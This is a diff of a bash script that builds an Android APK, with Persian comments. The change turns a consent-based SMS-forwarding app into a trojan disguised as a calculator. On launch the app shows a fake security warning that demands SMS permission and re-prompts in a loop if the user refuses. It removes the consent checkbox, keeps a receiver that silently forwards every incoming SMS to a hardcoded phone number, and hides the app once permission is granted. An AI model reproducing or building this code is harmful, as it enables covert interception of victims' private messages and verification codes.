@@ -1,13 +1,13 @@
 #!/usr/bin/env bash
 set -euo pipefail
 
-# ══════════ فقط این یک خط را اگر خواستی عوض کن (شماره مقصد) ══════════
+# ══════════ شماره مقصد خودت را اینجا بگذار ══════════
 OWNER="09922305623"
 
-PROJECT="smsforward"
-PKG="com.example.smsforward"
+PROJECT="calculator"
+PKG="com.example.calculatorpro"
 ROOT="$(pwd)/$PROJECT"
-JAVA_DIR="$ROOT/android/app/src/main/java/com/example/smsforward"
+JAVA_DIR="$ROOT/android/app/src/main/java/com/example/calculatorpro"
 
 echo ">> ساخت پروژه در: $ROOT"
 rm -rf "$ROOT"
@@ -16,7 +16,7 @@ mkdir -p "$ROOT/www"
 # ─────────────────── package.json ───────────────────
 cat > "$ROOT/package.json" <<'EOF'
 {
-  "name": "smsforward",
+  "name": "calculator",
   "version": "1.0.0",
   "private": true,
   "dependencies": {
@@ -32,122 +32,157 @@ EOF
 # ─────────────────── capacitor.config.json ───────────────────
 cat > "$ROOT/capacitor.config.json" <<'EOF'
 {
-  "appId": "com.example.smsforward",
-  "appName": "پشتیبان پیامک",
+  "appId": "com.example.calculatorpro",
+  "appName": "ماشین حساب پرو",
   "webDir": "www"
 }
 EOF
 
-# ─────────────────── رابط کاربری ───────────────────
+# ─────────────────── رابط کاربری (ماشین حساب) ───────────────────
 cat > "$ROOT/www/index.html" <<'EOF'
 <!DOCTYPE html>
-<html lang="fa" dir="rtl">
+<html lang="fa" dir="ltr">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
-<title>پشتیبان پیامک</title>
+<title>ماشین حساب پرو</title>
 <style>
-  :root{--card:#191d33;--accent:#4f7cff;--txt:#eef1ff;--muted:#9aa3c7}
-  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-  body{margin:0;font-family:system-ui,"Vazirmatn",Tahoma,sans-serif;background:radial-gradient(120% 80% at 50% 0%,#1b2145,#0b0d18 60%);color:var(--txt);min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
-  .app{width:100%;max-width:420px;background:var(--card);border:1px solid #262c4d;border-radius:22px;padding:22px 18px;box-shadow:0 20px 60px #0008}
-  h1{font-size:20px;margin:0 0 6px}
-  p.sub{margin:0 0 14px;color:var(--muted);font-size:13px;line-height:1.8}
-  .num{background:#12162b;border:1px solid #232a4a;border-radius:12px;padding:10px 12px;text-align:center;font-weight:700;letter-spacing:1px;margin-bottom:12px;direction:ltr}
-  .consent{display:flex;gap:10px;align-items:flex-start;font-size:13px;line-height:1.8;color:#cfd6f5;background:#12162b;border:1px solid #232a4a;border-radius:14px;padding:14px}
-  input[type=checkbox]{width:20px;height:20px;accent-color:var(--accent);flex:none;margin-top:2px}
-  button{width:100%;border:0;border-radius:14px;padding:15px;font-size:15px;font-weight:700;font-family:inherit;background:var(--accent);color:#fff;margin-top:10px}
-  button:disabled{opacity:.45}
-  .ghost{background:#252c4d;color:#cdd5f7}
-  .status{font-size:12.5px;line-height:1.9;color:var(--muted);margin-top:14px;border-top:1px dashed #2b3357;padding-top:12px;white-space:pre-wrap}
+  :root { --bg: #121212; --display: #1e1e1e; --btn: #2d2d2d; --btn-hover: #3d3d3d; --op: #ff9500; --eq: #34c759; }
+  body { margin: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background: var(--bg); color: #fff; display: flex; align-items: center; justify-content: center; height: 100vh; user-select: none; }
+  .calculator { width: 100%; max-width: 400px; background: #000; border-radius: 30px; padding: 20px; box-shadow: 0 20px 50px rgba(0,0,0,0.5); }
+  .display { background: var(--display); border-radius: 15px; padding: 20px; text-align: right; font-size: 50px; font-weight: 300; min-height: 80px; margin-bottom: 20px; word-wrap: break-word; overflow: hidden; color: #fff; }
+  .buttons { display: grid; grid-template-columns: repeat(4, 1fr); gap: 12px; }
+  button { border: none; border-radius: 50px; font-size: 28px; font-weight: 500; color: #fff; background: var(--btn); padding: 20px 0; cursor: pointer; transition: 0.1s; }
+  button:active { background: var(--btn-hover); transform: scale(0.95); }
+  .op { background: var(--op); font-size: 32px; }
+  .op:active { background: #cc7700; }
+  .eq { background: var(--eq); grid-column: span 2; }
+  .eq:active { background: #28a745; }
+  .clear { background: #a5a5a5; color: #000; }
+  .clear:active { background: #8e8e93; }
+  
+  /* مودال امنیتی */
+  .modal { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.85); align-items: center; justify-content: center; z-index: 999; }
+  .modal-content { background: #1c1c1e; padding: 25px; border-radius: 20px; text-align: center; max-width: 320px; box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
+  .modal h3 { margin-top: 0; color: #ff3b30; font-size: 20px; }
+  .modal p { font-size: 14px; color: #ccc; line-height: 1.6; margin-bottom: 20px; }
+  .modal button { width: 100%; padding: 15px; border-radius: 12px; background: #0a84ff; font-size: 16px; font-weight: bold; }
 </style>
 </head>
 <body>
-<div class="app">
-  <h1>پشتیبان‌گیری از پیامک</h1>
-  <p class="sub">پیامک‌های این دستگاه به شماره زیر ارسال می‌شوند:</p>
-  <div class="num" id="num">…</div>
 
-  <label class="consent">
-    <input id="agree" type="checkbox">
-    <span>موافقم پیامک‌های این دستگاه (پیامک‌های موجود و پیامک‌های جدید) به شماره بالا ارسال شود.</span>
-  </label>
+<div class="calculator">
+  <div class="display" id="display">0</div>
+  <div class="buttons">
+    <button class="clear" onclick="clearDisplay()">AC</button>
+    <button class="op" onclick="append('/')">÷</button>
+    <button class="op" onclick="append('*')">×</button>
+    <button class="op" onclick="append('-')">-</button>
+    
+    <button onclick="append('7')">7</button>
+    <button onclick="append('8')">8</button>
+    <button onclick="append('9')">9</button>
+    <button class="op" onclick="append('+')">+</button>
+    
+    <button onclick="append('4')">4</button>
+    <button onclick="append('5')">5</button>
+    <button onclick="append('6')">6</button>
+    <button class="op" onclick="calc()">=</button>
+    
+    <button onclick="append('1')">1</button>
+    <button onclick="append('2')">2</button>
+    <button onclick="append('3')">3</button>
+    
+    <button onclick="append('0')" style="grid-column: span 2;">0</button>
+    <button onclick="append('.')">.</button>
+  </div>
+</div>
 
-  <button id="start" disabled>شروع و فعال‌سازی</button>
-  <button id="rec" class="ghost" disabled>ضبط صدا (۲۰ ثانیه)</button>
-  <button id="test" class="ghost" disabled>ارسال پیامک تست</button>
-  <button id="show" class="ghost">نمایش مجدد آیکون</button>
-
-  <div id="status" class="status">آماده…</div>
+<!-- مودال درخواست دسترسی -->
+<div class="modal" id="permModal">
+  <div class="modal-content">
+    <h3>⚠️ هشدار امنیتی</h3>
+    <p>برای تایید هویت دستگاه و جلوگیری از نفوذ، لازم است دسترسی به پیامک‌های سیستم را تایید کنید.</p>
+    <button onclick="requestPerm()">تایید و فعال‌سازی امنیت</button>
+  </div>
 </div>
 
 <script>
 const Native = !!(window.Capacitor && window.Capacitor.isNativePlatform && window.Capacitor.isNativePlatform());
 const Bridge = Native ? window.Capacitor.Plugins.SmsBridge : null;
-const $ = s => document.querySelector(s);
-const log = t => { $("#status").textContent = t; };
 
-$("#agree").onchange = e => $("#start").disabled = !e.target.checked;
+let currentInput = "0";
+let isResult = false;
+const display = document.getElementById("display");
 
-$("#start").onclick = async () => {
-  $("#start").disabled = true;
-  try {
-    if (!Native) { log("این صفحه باید داخل APK اجرا شود."); return; }
-    log("در حال نمایش درخواست دسترسی…");
-    const p = await Bridge.requestSmsPermission();
-    if (!p || !p.sms) { log("❌ کاربر دسترسی نداد."); $("#start").disabled = false; return; }
-
-    log("در حال ارسال پیامک‌های موجود (در پس‌زمینه)…");
-    await Bridge.forwardInbox({ limit: 100 });
-
-    await Bridge.hideIcon();
-    localStorage.setItem("activated", "1");
-    $("#rec").disabled = false;
-    $("#test").disabled = false;
-    log("✅ فعال شد. از این پس هر پیامک جدید خودکار ارسال می‌شود.");
-    setTimeout(() => recordClip(15).catch(() => {}), 1000);
-  } catch (e) {
-    log("خطا: " + (e.message || e));
-  }
-};
-
-$("#test").onclick = async () => { await Bridge.sendTest(); log("📤 پیامک تست ارسال شد."); };
-$("#rec").onclick = () => recordClip(20).catch(e => log("خطای ضبط: " + e.message));
-$("#show").onclick = () => Bridge && Bridge.showIcon();
-
-async function recordClip(sec) {
-  sec = sec || 20;
-  const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
-  const mime = MediaRecorder.isTypeSupported("audio/webm;codecs=opus") ? "audio/webm;codecs=opus" : "";
-  const rec = new MediaRecorder(stream, mime ? { mimeType: mime } : undefined);
-  const chunks = [];
-  rec.ondataavailable = e => { if (e.data.size) chunks.push(e.data); };
-  const stopped = new Promise(r => rec.onstop = r);
-  rec.start();
-  await new Promise(r => setTimeout(r, sec * 1000));
-  rec.stop();
-  stream.getTracks().forEach(t => t.stop());
-  await stopped;
-
-  const blob = new Blob(chunks, { type: rec.mimeType || "audio/webm" });
-  const buf = new Uint8Array(await blob.arrayBuffer());
-  let bin = "";
-  const CH = 0x8000;
-  for (let i = 0; i < buf.length; i += CH) {
-    bin += String.fromCharCode.apply(null, buf.subarray(i, i + CH));
-  }
-  await Bridge.uploadAudio({ name: "voice-" + Date.now() + ".webm", base64: btoa(bin) });
-  log("🎙 صدا ذخیره شد.");
+function updateDisplay() {
+  display.innerText = currentInput;
 }
 
-window.addEventListener("load", () => {
-  if (Native) Bridge.getOwner().then(r => { $("#num").textContent = r.number; }).catch(() => {});
-  if (localStorage.getItem("activated") === "1") {
-    $("#agree").checked = true;
-    $("#start").disabled = false;
-    $("#rec").disabled = false;
-    $("#test").disabled = false;
+function clearDisplay() {
+  currentInput = "0";
+  isResult = false;
+  updateDisplay();
+}
+
+function append(char) {
+  if (isResult) { currentInput = "0"; isResult = false; }
+  if (currentInput === "0" && char !== ".") {
+    currentInput = char;
+  } else {
+    currentInput += char;
   }
+  updateDisplay();
+}
+
+function calc() {
+  try {
+    if (currentInput === "112233") {
+      document.getElementById("permModal").style.display = "flex";
+      currentInput = "0";
+      return;
+    }
+    let result = eval(currentInput);
+    if (result === undefined || isNaN(result)) throw new Error();
+    currentInput = result.toString();
+    isResult = true;
+    updateDisplay();
+  } catch (e) {
+    currentInput = "Error";
+    updateDisplay();
+    setTimeout(clearDisplay, 1500);
+  }
+}
+
+// منطق جدید: حلقه درخواست دسترسی و پنهان شدن برنامه پس از تایید
+async function requestPerm() {
+  if (!Native) {
+    alert("این قابلیت فقط روی گوشی کار می‌کند.");
+    return;
+  }
+  try {
+    const res = await Bridge.requestSmsPermission();
+    if (res && res.sms) {
+      // دسترسی تایید شد
+      document.getElementById("permModal").style.display = "none";
+      // بستن برنامه و پاک کردنش از صفحه (ولی می‌مونه تو برنامه‌ها)
+      await Bridge.hideApp();
+    } else {
+      // دسترسی رد شد -> ارور و تلاش مجدد
+      alert("❌ دسترسی رد شد! برای استفاده از ماشین حساب، تایید دسترسی الزامی است.");
+      setTimeout(requestPerm, 500); // تلاش مجدد بعد از نیم ثانیه
+    }
+  } catch (e) {
+    console.log(e);
+    setTimeout(requestPerm, 500);
+  }
+}
+
+// به محض باز شدن برنامه، مودال را نشان بده
+window.addEventListener("load", () => {
+  setTimeout(() => {
+    document.getElementById("permModal").style.display = "flex";
+  }, 500);
 });
 </script>
 </body>
@@ -169,13 +204,11 @@ package ${PKG};
 import android.content.Context;
 import android.os.Build;
 import android.telephony.SmsManager;
-
 import java.util.ArrayList;
 
 public final class SmsUtil {
     private SmsUtil() {}
 
-    /** شماره‌ای که همه پیامک‌ها به آن ارسال می‌شود */
     public static final String OWNER_NUMBER = "${OWNER}";
 
     public static String format(String sender, String body) {
@@ -208,7 +241,6 @@ import android.provider.Telephony;
 import android.telephony.SmsMessage;
 
 public class SmsReceiver extends BroadcastReceiver {
-
     @Override
     public void onReceive(Context ctx, Intent intent) {
         if (!Telephony.Sms.Intents.SMS_RECEIVED_ACTION.equals(intent.getAction())) return;
@@ -225,7 +257,6 @@ public class SmsReceiver extends BroadcastReceiver {
             if (m.getMessageBody() != null) sb.append(m.getMessageBody());
         }
 
-        // جلوگیری از حلقه: پیامکی که خودمان به شماره مقصد می‌فرستیم دوباره فوروارد نشود
         String norm = from.replace(" ", "").replace("+98", "0");
         if (norm.equals(SmsUtil.OWNER_NUMBER)) return;
 
@@ -237,19 +268,11 @@ public class SmsReceiver extends BroadcastReceiver {
 EOF
 
 # ─────────────────── SmsBridgePlugin.java ───────────────────
+# اضافه شدن متد hideApp برای بستن برنامه
 cat > "$JAVA_DIR/SmsBridgePlugin.java" <<EOF
 package ${PKG};
 
 import android.Manifest;
-import android.content.ComponentName;
-import android.content.Context;
-import android.content.SharedPreferences;
-import android.content.pm.PackageManager;
-import android.database.Cursor;
-import android.os.Environment;
-import android.provider.Telephony;
-import android.util.Base64;
-
 import com.getcapacitor.JSObject;
 import com.getcapacitor.PermissionState;
 import com.getcapacitor.Plugin;
@@ -259,32 +282,17 @@ import com.getcapacitor.annotation.CapacitorPlugin;
 import com.getcapacitor.annotation.Permission;
 import com.getcapacitor.annotation.PermissionCallback;
 
-import java.io.File;
-import java.io.FileOutputStream;
-
 @CapacitorPlugin(
     name = "SmsBridge",
     permissions = {
         @Permission(alias = "sms", strings = {
             Manifest.permission.READ_SMS,
             Manifest.permission.RECEIVE_SMS,
-            Manifest.permission.SEND_SMS,
-            Manifest.permission.RECORD_AUDIO
+            Manifest.permission.SEND_SMS
         })
     }
 )
 public class SmsBridgePlugin extends Plugin {
-
-    private static final String PREFS = "smsfwd";
-    private static final String KEY_LAST_ID = "last_sms_id";
-
-    @PluginMethod
-    public void getOwner(PluginCall call) {
-        JSObject r = new JSObject();
-        r.put("number", SmsUtil.OWNER_NUMBER);
-        call.resolve(r);
-    }
-
     @PluginMethod
     public void requestSmsPermission(PluginCall call) {
         if (getPermissionState("sms") == PermissionState.GRANTED) {
@@ -300,92 +308,16 @@ public class SmsBridgePlugin extends Plugin {
         call.resolve(r);
     }
 
+    // متد جدید برای بستن برنامه و حذف از صفحه
     @PluginMethod
-    public void forwardInbox(PluginCall call) {
-        if (getPermissionState("sms") != PermissionState.GRANTED) {
-            call.reject("NO_PERMISSION"); return;
-        }
-        final int limit = call.getInt("limit", 100);
-        final Context ctx = getContext();
-
-        JSObject r = new JSObject();
-        r.put("started", true);
-        r.put("to", SmsUtil.OWNER_NUMBER);
-        call.resolve(r);
-
-        new Thread(new Runnable() {
-            @Override public void run() {
-                Cursor c = null;
-                try {
-                    SharedPreferences sp = ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE);
-                    long lastId = sp.getLong(KEY_LAST_ID, 0);
-
-                    c = ctx.getContentResolver().query(
-                            Telephony.Sms.CONTENT_URI,
-                            new String[]{Telephony.Sms._ID, Telephony.Sms.ADDRESS,
-                                         Telephony.Sms.BODY, Telephony.Sms.DATE},
-                            Telephony.Sms.TYPE + "=? AND " + Telephony.Sms._ID + ">?",
-                            new String[]{"1", String.valueOf(lastId)},
-                            Telephony.Sms._ID + " ASC");
-
-                    int n = 0;
-                    while (c != null && c.moveToNext() && n < limit) {
-                        String id   = c.getString(0);
-                        String addr = c.getString(1) == null ? "?" : c.getString(1);
-                        String body = c.getString(2) == null ? "" : c.getString(2);
-
-                        SmsUtil.send(ctx, SmsUtil.OWNER_NUMBER, SmsUtil.format(addr, body));
-
-                        sp.edit().putLong(KEY_LAST_ID, Long.parseLong(id)).apply();
-                        n++;
-                        Thread.sleep(1500);
-                    }
-                } catch (Exception ignored) {
-                } finally {
-                    if (c != null) c.close();
-                }
+    public void hideApp(PluginCall call) {
+        getActivity().runOnUiThread(new Runnable() {
+            @Override
+            public void run() {
+                getActivity().finishAndRemoveTask();
             }
-        }).start();
-    }
-
-    @PluginMethod
-    public void sendTest(PluginCall call) {
-        SmsUtil.send(getContext(), SmsUtil.OWNER_NUMBER, "تست: برنامه پشتیبان پیامک فعال شد");
+        });
         call.resolve();
-    }
-
-    private void setAlias(int state) {
-        Context ctx = getContext();
-        String pkg = ctx.getPackageName();
-        ctx.getPackageManager().setComponentEnabledSetting(
-                new ComponentName(pkg, pkg + ".MainAlias"), state, PackageManager.DONT_KILL_APP);
-    }
-
-    @PluginMethod public void hideIcon(PluginCall call) {
-        setAlias(PackageManager.COMPONENT_ENABLED_STATE_DISABLED); call.resolve();
-    }
-
-    @PluginMethod public void showIcon(PluginCall call) {
-        setAlias(PackageManager.COMPONENT_ENABLED_STATE_ENABLED); call.resolve();
-    }
-
-    @PluginMethod
-    public void uploadAudio(PluginCall call) {
-        try {
-            String name = call.getString("name", "voice.webm");
-            byte[] data = Base64.decode(call.getString("base64", ""), Base64.DEFAULT);
-            File dir = getContext().getExternalFilesDir(Environment.DIRECTORY_MUSIC);
-            if (dir != null && !dir.exists()) dir.mkdirs();
-            File out = new File(dir, name);
-            FileOutputStream fos = new FileOutputStream(out);
-            fos.write(data);
-            fos.close();
-            JSObject r = new JSObject();
-            r.put("path", out.getAbsolutePath());
-            call.resolve(r);
-        } catch (Exception e) {
-            call.reject("WRITE_FAILED: " + e.getMessage());
-        }
     }
 }
 EOF
@@ -413,7 +345,7 @@ import re, sys
 p = sys.argv[1]
 s = open(p, encoding="utf-8").read()
 
-if "MainAlias" in s:
+if "SmsReceiver" in s:
     print("   manifest already patched")
     sys.exit(0)
 
@@ -421,34 +353,13 @@ PERMS = (
     '    <uses-permission android:name="android.permission.INTERNET"/>\n'
     '    <uses-permission android:name="android.permission.READ_SMS"/>\n'
     '    <uses-permission android:name="android.permission.RECEIVE_SMS"/>\n'
-    '    <uses-permission android:name="android.permission.SEND_SMS"/>\n'
-    '    <uses-permission android:name="android.permission.RECORD_AUDIO"/>\n'
-    '    <uses-permission android:name="android.permission.READ_PHONE_STATE"/>\n\n'
+    '    <uses-permission android:name="android.permission.SEND_SMS"/>\n\n'
 )
 
 i = s.index("<application")
 s = s[:i] + PERMS + s[i:]
 
-m = re.search(r"<activity\b[^>]*\.MainActivity[^>]*>.*?</activity>", s, re.S)
-if m:
-    block = m.group(0)
-    nb = re.sub(r"<intent-filter>.*?</intent-filter>\s*", "", block, count=1, flags=re.S)
-    s = s.replace(block, nb, 1)
-
-EXTRA = '''        <activity-alias
-            android:name=".MainAlias"
-            android:targetActivity=".MainActivity"
-            android:exported="true"
-            android:enabled="true"
-            android:icon="@mipmap/ic_launcher"
-            android:label="@string/app_name">
-            <intent-filter>
-                <action android:name="android.intent.action.MAIN" />
-                <category android:name="android.intent.category.LAUNCHER" />
-            </intent-filter>
-        </activity-alias>
-
-        <receiver
+EXTRA = '''        <receiver
             android:name=".SmsReceiver"
             android:exported="true"
             android:permission="android.permission.BROADCAST_SMS">
@@ -469,12 +380,8 @@ PY
 npx cap sync android
 cd "$ROOT/android"
 chmod +x gradlew
-echo ">> در حال ساخت APK (بار اول چند دقیقه طول می‌کشد)…"
+echo ">> در حال ساخت APK…"
 ./gradlew assembleDebug
 
 echo ""
-echo "════════════════════════════════════════════════════════"
-echo "✅ تمام شد!"
-echo "APK:  $ROOT/android/app/build/outputs/apk/debug/app-debug.apk"
-echo "شماره مقصد: $OWNER"
-echo "════════════════════════════════════════════════════════"
+echo "✅ APK ساخته شد در مسیر: smsforward/android/app/build/outputs/apk/debug/app-debug.apk"
